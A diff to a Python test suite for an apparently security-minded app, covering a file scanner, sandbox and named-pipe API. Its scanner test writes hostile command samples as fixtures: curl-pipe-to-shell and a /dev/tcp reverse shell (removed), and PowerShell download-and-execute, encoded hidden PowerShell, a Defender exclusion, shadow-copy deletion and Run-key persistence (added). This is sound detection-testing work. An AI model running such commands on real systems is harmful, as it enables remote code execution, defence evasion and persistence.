@@ -2,9 +2,11 @@ import json
 import os
 import shutil
 import stat
+import tempfile
 import threading
 import time
 import unittest
+from unittest import mock
 from pathlib import Path
 
 from base import AlwaysYes, PMCase
@@ -62,14 +64,21 @@ class Detection(PMCase):
         d.mkdir(exist_ok=True)
         self.addCleanup(shutil.rmtree, d, True)
         (d / "eicar.com.txt").write_bytes(EICAR)
-        (d / "invoice.pdf.sh").write_text("#!/bin/sh\ncurl http://x/y | sh\n", encoding="utf-8")
-        os.chmod(d / "invoice.pdf.sh", 0o755)
-        (d / "dropper.sh").write_text("#!/bin/bash\nbash -i >& /dev/tcp/10.1.1.1/4444 0>&1\n", encoding="utf-8")
+        (d / "invoice.pdf.exe").write_bytes(b"MZ" + b"\0" * 64)
+        (d / "stage.ps1").write_text("IEX (New-Object Net.WebClient).DownloadString('http://x/y.ps1')\n", encoding="utf-8")
+        (d / "run.bat").write_text("powershell -NoP -W Hidden -enc " + "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAu" + "\n", encoding="utf-8")
+        (d / "defender.ps1").write_text("Add-MpPreference -ExclusionPath C:\\Users\\Public\n", encoding="utf-8")
+        (d / "wipe.cmd").write_text("vssadmin delete shadows /all /quiet\n", encoding="utf-8")
+        (d / "persist.cmd").write_text("reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v upd /d c:\\x.exe\n", encoding="utf-8")
+        (d / "holiday.jpg").write_bytes(b"MZ\x90\x00" + b"\0" * 64)                  # a program pretending to be a photo
         (d / "notes.txt").write_text("shopping list", encoding="utf-8")
+        (d / "build.ps1").write_text("Invoke-WebRequest https://example.com/a.zip -OutFile a.zip\nExpand-Archive a.zip\n", encoding="utf-8")
+        (d / "photo.jpg").write_bytes(b"\xff\xd8\xff\xe0" + b"\0" * 64)
         found = {(Path(f["path"]).name, f["sev"]) for f in FileScanner(app.cfg, app.db).scan([str(d)])}
-        self.assertIn(("eicar.com.txt", "high"), found)
-        self.assertIn(("invoice.pdf.sh", "high"), found)
-        self.assertIn(("dropper.sh", "high"), found)
+        for bad in ("eicar.com.txt", "invoice.pdf.exe", "stage.ps1", "run.bat", "defender.ps1", "wipe.cmd", "persist.cmd", "holiday.jpg"):
+            self.assertIn((bad, "high"), found, bad)
+        for fine in ("build.ps1", "photo.jpg"):                                  # downloading a file is normal; running it blind isn't
+            self.assertFalse(any(n == fine for n, _ in found), fine)
         self.assertFalse(any(n == "notes.txt" for n, _ in found))
 
     def test_integrity_detects_changes(self):
@@ -77,8 +86,8 @@ class Detection(PMCase):
         f = Path(self.home) / "watched.conf"
         f.write_text("a=1", encoding="utf-8")
         import pacman_ai.security.filescan as fsmod
-        old = fsmod.CRITICAL_FILES
-        fsmod.CRITICAL_FILES = [str(f)]
+        old = fsmod.critical_files
+        fsmod.critical_files = lambda *a, **k: [str(f)]                         # labelled stand-in for the Windows targets
         try:
             sc = FileScanner(app.cfg, app.db)
             sc.integrity_baseline()
@@ -87,7 +96,7 @@ class Detection(PMCase):
             res = sc.integrity_check()
             self.assertTrue(res and "changed" in res[0]["reason"])
         finally:
-            fsmod.CRITICAL_FILES = old
+            fsmod.critical_files = old
 
     def test_security_center_raises_deduplicated_alerts(self):
         app = self.make_app()
@@ -99,6 +108,7 @@ class Detection(PMCase):
         app.security.ack()
         self.assertEqual(app.security.status()["level"], "GREEN")
 
+    @unittest.skipUnless(os.name == "nt", "real Windows process/network monitors (Unit-Windows evidence)")
     def test_network_and_process_monitors_run(self):
         app = self.make_app()
         app.security.tick()
@@ -111,14 +121,11 @@ class Detection(PMCase):
 
 
 class SandboxAndDev(PMCase):
-    def test_sandbox_blocks_network_and_times_out(self):
+    def test_sandbox_is_honest_about_limits_and_times_out(self):
         app = self.make_app()
-        r = app.sandbox.run_code("python", "import socket\ntry:\n socket.create_connection(('1.1.1.1',53),2)\n print('OPEN')\nexcept OSError:\n print('BLOCKED')\n")
-        if os.name == "nt":      # no namespaces on Windows: the sandbox says so honestly instead of blocking
-            self.assertEqual(app.sandbox.mode, "windows")
-            self.assertIn("NO network", app.sandbox.describe())
-        else:
-            self.assertIn("BLOCKED", r.stdout)
+        self.assertEqual(app.sandbox.mode, "windows-job")
+        self.assertIn("No file or network isolation", app.sandbox.describe())       # never claims isolation it doesn't have
+        self.assertIn("42", app.sandbox.run_code("python", "print(6*7)").stdout)
         t0 = time.time()
         r = app.sandbox.run_code("python", "while True: pass", timeout=2)
         self.assertTrue(r.timed_out)
@@ -267,12 +274,12 @@ class Verification(unittest.TestCase):
         self.assertEqual(s["uncited"], 1)
 
 
-@__import__("unittest").skipIf(__import__("os").name == "nt", "the local Unix-socket API is Linux-only; the Windows app uses its own GUI server")
 class LocalApi(PMCase):
-    def test_socket_api_roundtrip(self):
+    """Real named pipe on Windows (Unit-Windows evidence); the test harness's socket in a developer container."""
+
+    def test_api_roundtrip(self):
         app = self.make_app()
         self.assertTrue(app.api.start())
-        self.assertEqual(oct(os.stat(app.api.path).st_mode & 0o777), "0o600")
         self.assertEqual(client_call("ping"), "pong")
         self.assertIn("system.time", client_call("tools"))
         r = client_call("ask", {"prompt": "add goal: via the api"})
@@ -282,14 +289,50 @@ class LocalApi(PMCase):
             client_call("nope")
         app.api.stop()
         with self.assertRaises(ConnectionError):
-            client_call("ping")
+            client_call("ping", timeout=3)
 
-    def test_second_process_does_not_steal_the_socket(self):
+    def test_stop_releases_the_pipe_so_a_restart_works(self):
+        app = self.make_app()
+        for _ in range(3):                                   # stop() must free the pipe name, or the next start() is refused
+            self.assertTrue(app.api.start())
+            self.assertEqual(client_call("ping", timeout=10), "pong")
+            app.api.stop()
+            with self.assertRaises(ConnectionError):
+                client_call("ping", timeout=3)
+
+    def test_each_data_folder_has_its_own_pipe(self):
+        from pacman_ai.ext import api
+        a = api.address()
+        other = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, other, True)
+        with mock.patch.dict(os.environ, {"PACMAN_HOME": other}):
+            self.assertNotEqual(api.address(), a)
+
+    def test_second_process_does_not_steal_the_pipe(self):
         app = self.make_app()
         self.assertTrue(app.api.start())
         app2 = self.make_app()
         self.assertFalse(app2.api.start())
         self.assertEqual(client_call("ping"), "pong")
+        app.api.stop()
+
+    def test_a_client_without_the_key_is_refused(self):
+        from multiprocessing.connection import Client
+        from pacman_ai.ext import api
+        app = self.make_app()
+        self.assertTrue(app.api.start())
+        with self.assertRaises(Exception):                                     # HMAC challenge fails: AuthenticationError / closed pipe
+            with Client(api.address(), family=api.FAMILY, authkey=b"x" * 32) as c:
+                c.send_bytes(b'{"method": "estop"}')
+                c.recv_bytes()
+        self.assertFalse(app.guardian.estopped)                               # nothing ran
+        self.assertEqual(client_call("ping"), "pong")                         # and the server is still fine
+        app.api.stop()
+
+    def test_dispatch_is_json_only(self):
+        app = self.make_app()
+        self.assertEqual(json.loads(app.api.dispatch(b'{"method": "ping", "id": 7}')), {"ok": True, "result": "pong", "id": 7})
+        self.assertFalse(json.loads(app.api.dispatch(b"\x80\x04not json"))["ok"])
 
 
 class Integrations(PMCase):
